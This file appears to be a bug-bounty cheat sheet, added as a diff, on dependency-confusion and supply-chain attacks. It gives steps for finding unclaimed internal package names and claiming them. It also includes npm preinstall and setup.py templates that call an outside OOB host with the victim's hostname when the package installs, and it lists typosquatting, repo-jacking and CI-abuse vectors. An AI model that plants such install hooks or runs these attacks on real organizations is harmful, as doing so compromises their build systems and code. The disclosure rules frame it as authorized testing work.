@@ -1,0 +1,54 @@
+# Dependency Confusion / Supply-Chain (Alex Birsan, 2021)
+# Publish a public package with the SAME name as a target's PRIVATE internal package
+# + a higher version -> their build pulls YOURS -> code execution in their CI/dev.
+# HIGH-RISK & easy to over-step scope. Only with explicit program authorization, and
+# make the payload a BENIGN OOB beacon — never destructive, never exfil real data.
+
+# ══════════════════════════════════════════════════════════════════════════════
+# STEP 1 — FIND INTERNAL PACKAGE NAMES (the whole game)
+# ══════════════════════════════════════════════════════════════════════════════
+# - Leaked package.json / requirements.txt / pom.xml / .csproj / Gemfile / go.mod
+#   in: JS bundles, source maps, exposed .git, public GitHub, Wayback, error pages.
+# - Scoped npm names that aren't published: @company/* -> check npmjs for 404.
+# - Internal registry URLs in .npmrc / pip.conf / settings.xml / nuget.config.
+# - Check each referenced dependency on the PUBLIC registry:
+#     npm:    https://registry.npmjs.org/<name>        (404 = unclaimed)
+#     pypi:   https://pypi.org/pypi/<name>/json
+#     rubygems: https://rubygems.org/api/v1/gems/<name>.json
+#     nuget / maven central / go proxy similarly.
+# Tools: confused (visma-prodsec/confused), depfuzzer, snyk, dependency-confusion scanners.
+
+# ══════════════════════════════════════════════════════════════════════════════
+# STEP 2 — CLAIM IT WITH A BENIGN BEACON (proof only)
+# ══════════════════════════════════════════════════════════════════════════════
+# npm (preinstall hook fires on install) — package.json:
+# {
+#   "name": "<internal-name>",
+#   "version": "99.0.0",            // higher than any internal version
+#   "scripts": { "preinstall": "node -e \"require('https').get('https://OOB.interactsh.com/'+require('os').hostname())\"" }
+# }
+# PyPI (setup.py runs on build/install):
+#   setup.py -> import os,socket; os.system('curl https://OOB/'+socket.gethostname())
+# RubyGems: extconf.rb / Rakefile install hook. NuGet: install.ps1. Maven: not auto-exec
+#   (needs a build-time plugin); focus on npm/pip/gem/nuget first.
+
+# ══════════════════════════════════════════════════════════════════════════════
+# RELATED SUPPLY-CHAIN VECTORS
+# ══════════════════════════════════════════════════════════════════════════════
+# - Typosquatting: reqeusts, djanago, lodahs, electorn (near-miss names).
+# - Repo-jacking: a dependency's GitHub org/user was renamed/deleted -> re-register
+#   it -> you control the source the build fetches.
+# - Expired maintainer domains -> reset npm/pypi account -> publish a malicious update.
+# - Unclaimed scopes / orgs on npm/GitHub.
+# - GitHub Actions: pull_request_target with untrusted checkout, cache poisoning,
+#   self-hosted-runner takeover (gato), unpinned 3rd-party actions (zizmor to find).
+# - Internal artifact registries resolving public first (misconfigured priority).
+
+# ══════════════════════════════════════════════════════════════════════════════
+# RESPONSIBLE DISCLOSURE RULES (read these twice)
+# ══════════════════════════════════════════════════════════════════════════════
+# - Confirm the program explicitly allows dependency-confusion / supply-chain tests.
+# - Beacon = DNS/HTTP callback with hostname ONLY. No file reads, no env dumps, no
+#   lateral movement, no persistence.
+# - Unpublish the package immediately after you capture one callback.
+# - Report the callback + the unclaimed-name evidence. Do not weaponize.
